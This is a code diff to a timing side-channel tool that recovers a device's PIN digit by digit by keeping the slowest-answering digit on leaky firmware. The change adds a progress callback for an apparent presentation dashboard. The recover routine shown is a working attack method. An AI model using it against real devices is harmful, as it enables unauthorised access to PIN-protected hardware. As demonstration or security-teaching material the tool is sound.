@@ -116,7 +116,7 @@ def timed_median(dev, candidate, samples):
 
 
 # ----------------------- recover --------------------------
-def recover(dev, length, digits, samples, filler):
+def recover(dev, length, digits, samples, filler, on_event=None):
     """
     Guess the PIN digit by digit.
 
@@ -124,7 +124,19 @@ def recover(dev, length, digits, samples, filler):
     digit in that position (padding the rest with a fixed filler), and keep
     the digit whose answer is consistently the SLOWEST -- on the leaky
     firmware that is the correct one, because a correct digit costs extra time.
+
+    on_event(dict), if given, is called with live progress so a caller (e.g.
+    the presentation dashboard in tools/show/) can follow along without
+    reimplementing this loop or the transport:
+      {"type": "sample",       "position": i, "digit": d, "us": float}
+      {"type": "position_done","position": i, "digit": d, "us": float,
+                                "margin_us": float, "prefix": str}
+      {"type": "done", "pin": str, "answer": "OK"|"NO"}
     """
+    def emit(ev):
+        if on_event:
+            on_event(ev)
+
     known = ""
     print(f"Recovering a {length}-digit PIN  (digits={digits}, {samples} samples/try)\n")
     for pos in range(length):
@@ -133,6 +145,7 @@ def recover(dev, length, digits, samples, filler):
             candidate = known + d + (filler * (length - pos - 1))
             med, _ = timed_median(dev, candidate, samples)
             scores.append((med, d))
+            emit({"type": "sample", "position": pos, "digit": d, "us": med * 1e6})
         scores.sort(reverse=True)                    # slowest first
         best_med, best_d = scores[0]
         runner_med, _    = scores[1]
@@ -140,11 +153,14 @@ def recover(dev, length, digits, samples, filler):
         known += best_d
         print(f"  position {pos + 1}: '{best_d}'  "
               f"({best_med * 1e6:8.1f} us, +{margin:6.1f} us over 2nd)   prefix={known}")
+        emit({"type": "position_done", "position": pos, "digit": best_d,
+              "us": best_med * 1e6, "margin_us": margin, "prefix": known})
 
     print(f"\nRecovered PIN candidate: {known}")
     answer, _ = dev.try_pin(known)
     print(f"Verification: TRY {known} -> {answer}  "
           f"({'correct' if answer == 'OK' else 'wrong - try more samples or check wiring'})")
+    emit({"type": "done", "pin": known, "answer": answer})
     return known
 
 
